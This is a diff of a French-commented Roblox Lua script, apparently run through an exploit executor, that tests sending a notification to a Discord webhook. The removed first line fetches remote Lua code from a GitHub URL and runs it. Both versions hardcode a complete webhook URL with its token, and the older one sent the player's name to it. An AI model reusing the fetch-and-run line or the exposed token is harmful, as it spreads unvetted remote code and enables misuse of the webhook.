@@ -1,72 +1,39 @@
-loadstring(game:HttpGet("https://raw.githubusercontent.com/rk7sxxtoken-cmyk/pd/refs/heads/main/kat1.lua"))()
+-- PAS de loadstring au début, on teste juste le webhook
+local url = "https://discord.com/api/webhooks/1533477208629444708/_IzUCX3lsrxscHEVQhcLAdavTjqKEq3mPJRArsyYPHzOGdLo9yKwCG1qCXBr9DbrpgIc"
 
--- Script de test webhook Discord
-local HttpService = game:GetService("HttpService")
+local data = game:GetService("HttpService"):JSONEncode({
+    content = "@everyone Test notification!",
+    username = "Test Bot",
+    avatar_url = "https://www.roblox.com/favicon.ico"
+})
 
--- REMPLACEZ CECI PAR VOTRE NOUVEAU WEBHOOK
-local webhook_url = "https://discord.com/api/webhooks/1533477208629444708/_IzUCX3lsrxscHEVQhcLAdavTjqKEq3mPJRArsyYPHzOGdLo9yKwCG1qCXBr9DbrpgIc"
-
--- Création du message
-local data = {
-    content = "@everyone Test de notification depuis Roblox! 🎮",
-    embeds = {
-        {
-            title = "Test Webhook",
-            description = "Si vous voyez ce message, le webhook fonctionne!",
-            color = 16711680, -- Rouge
-            fields = {
-                {
-                    name = "Joueur",
-                    value = game.Players.LocalPlayer.Name,
-                    inline = true
-                },
-                {
-                    name = "Jeu",
-                    value = game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId).Name,
-                    inline = true
-                },
-                {
-                    name = "Timestamp",
-                    value = os.date("%Y-%m-%d %H:%M:%S"),
-                    inline = false
-                }
-            },
-            footer = {
-                text = "Test réussi!"
-            }
-        }
-    }
-}
-
--- Encodage en JSON
-local json_data = HttpService:JSONEncode(data)
-
--- Envoi de la requête
 local success, result = pcall(function()
-    local response = request({
-        Url = webhook_url,
+    return syn.request({
+        Url = url,
         Method = "POST",
         Headers = {
             ["Content-Type"] = "application/json"
         },
-        Body = json_data
+        Body = data
     })
-    return response
 end)
 
--- Vérification du résultat
 if success then
-    print("✅ Webhook envoyé avec succès!")
-    game:GetService("StarterGui"):SetCore("SendNotification", {
-        Title = "Succès",
-        Text = "Notification Discord envoyée!",
-        Duration = 5
-    })
+    print("✅ Succès! Réponse:", result.StatusCode, result.Body)
+    
+    -- Vérification du statut
+    if result.StatusCode == 204 then
+        print("🎉 Webhook reçu par Discord! Vérifiez le salon.")
+        game:GetService("StarterGui"):SetCore("SendNotification", {
+            Title = "Succès!",
+            Text = "Notification Discord envoyée!",
+            Duration = 5
+        })
+    elseif result.StatusCode == 429 then
+        print("⚠️ Rate limit - Réessayez dans quelques secondes")
+    else
+        print("❌ Erreur:", result.StatusCode, result.Body)
+    end
 else
-    warn("❌ Erreur d'envoi du webhook:", result)
-    game:GetService("StarterGui"):SetCore("SendNotification", {
-        Title = "Erreur",
-        Text = "Échec de l'envoi du webhook. Vérifiez l'URL.",
-        Duration = 5
-    })
+    print("❌ Échec de la requête:", result)
 end
